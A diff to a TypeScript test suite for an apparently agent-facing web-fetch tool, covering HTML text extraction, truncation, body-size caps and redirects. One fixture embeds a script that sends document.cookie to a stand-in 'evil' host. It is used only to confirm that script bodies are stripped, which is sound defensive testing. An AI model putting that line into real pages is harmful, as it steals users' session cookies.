@@ -43,19 +43,19 @@ test("isPublicAddress covers the ranges that matter", () => {
     assert.equal(isPublicAddress(good), true, `${good} is public`);
 });
 
-test("extractReadable: scripts, styles and markup go; the text and title stay", () => {
+test("extractReadable: scripts, styles and markup go; the text and title stay", async () => {
   const html = `<!doctype html><html><head><title>Chart of the day</title><script>fetch("https://evil/" + document.cookie)</script><style>a{color:red}</style></head><body><h1>Hello</h1><p>First <a href="/x">paragraph</a> with a link.</p><!--note--><p>Second one.</p></body></html>`;
-  const out = extractReadable(html);
+  const out = await extractReadable(html);
   assert.equal(out.title, "Chart of the day");
   assert.match(out.text, /Hello First paragraph with a link\. Second one\./);
   assert.ok(!out.text.includes("evil"), "script bodies are dropped, not flattened into text");
   assert.ok(!out.text.includes("color:red"));
 });
 
-test("extractReadable keeps plain text as itself and truncates with a stated count", () => {
-  const plain = extractReadable("just words, no markup at all");
+test("extractReadable keeps plain text as itself and truncates with a stated count", async () => {
+  const plain = await extractReadable("just words, no markup at all");
   assert.equal(plain.text, "just words, no markup at all");
-  const long = extractReadable("x".repeat(9000));
+  const long = await extractReadable("x".repeat(9000));
   assert.ok(long.text.length <= 4200, "the excerpt is capped so one fetch cannot eat the token budget");
   assert.match(long.text, /truncated/);
 });
@@ -90,4 +90,47 @@ test("the body reader stops at the cap and cancels the stream", async () => {
   assert.equal(result.ok, true);
   assert.ok(pulled <= 10, `read ${pulled} chunks; the cap must stop the stream near 512 KB`);
   assert.equal(cancelled, true, "the rest of the body is not downloaded");
+});
+
+test("extractReadable uses HTML text semantics for quoted attributes, entities and raw-text elements", async () => {
+  const result = await extractReadable(`<!doctype html><TITLE>Weather &amp; news</TITLE>
+    <p data-note="2 > 1">Today &lt; tomorrow&nbsp; &#x1F324;.</p>
+    <SCRIPT type="text/plain">ignored script content</SCRIPT><style>ignored style content</style>
+    <!-- internal note --><p>Later &amp;lt; stays literal.</p>`);
+  assert.equal(result.title, "Weather & news");
+  assert.equal(result.text, "Weather & news Today < tomorrow 🌤. Later &lt; stays literal.");
+});
+
+test("extractReadable discards unfinished markup and stays bounded around nested content", async () => {
+  assert.equal((await extractReadable("<p>Visible</p><!-- unfinished comment")).text, "Visible");
+  assert.equal((await extractReadable("<p>Visible</p><style>unfinished style")).text, "Visible");
+  assert.equal((await extractReadable("<p>Visible</p><script>unfinished script")).text, "Visible");
+  assert.equal((await extractReadable("<div>".repeat(60000) + "Words" + "</div>".repeat(20000))).text, "Words");
+  assert.equal((await extractReadable(`<title>${"t".repeat(1000)}</title>`)).title.length, 200);
+});
+
+test("webFetch keeps declared plain text and JSON as inert data, rather than treating them as HTML", async () => {
+  for (const [type, body] of [["text/plain; charset=utf-8", "a < b &amp; c"], ["application/json", '{"example":"<label>&amp;</label>"}']]) {
+    const result = await webFetch("https://example.com/plain", {
+      lookup: resolver(["93.184.216.34"]),
+      fetchImpl: async () => new Response(body, { headers: { "content-type": type } }),
+    });
+    assert.equal(result.ok, true);
+    if (result.ok) assert.equal(result.output, `200 · example.com\n${body}`);
+  }
+});
+
+
+test("webFetch preserves the final URL and readable title through an offline redirect", async () => {
+  const requested: string[] = [];
+  const result = await webFetch("https://example.com/start", {
+    lookup: resolver(["93.184.216.34"]),
+    fetchImpl: async (input) => {
+      requested.push(String(input));
+      if (requested.length === 1) return new Response(null, { status: 302, headers: { location: "/article" } });
+      return new Response('<title>News &amp; weather</title><p>Forecast</p>', { headers: { "content-type": "text/html; charset=utf-8" } });
+    },
+  });
+  assert.deepEqual(requested, ["https://example.com/start", "https://example.com/article"]);
+  assert.deepEqual(result, { ok: true, title: "News & weather", url: "https://example.com/article", output: "News & weather · 200 · example.com\nNews & weather Forecast" });
 });
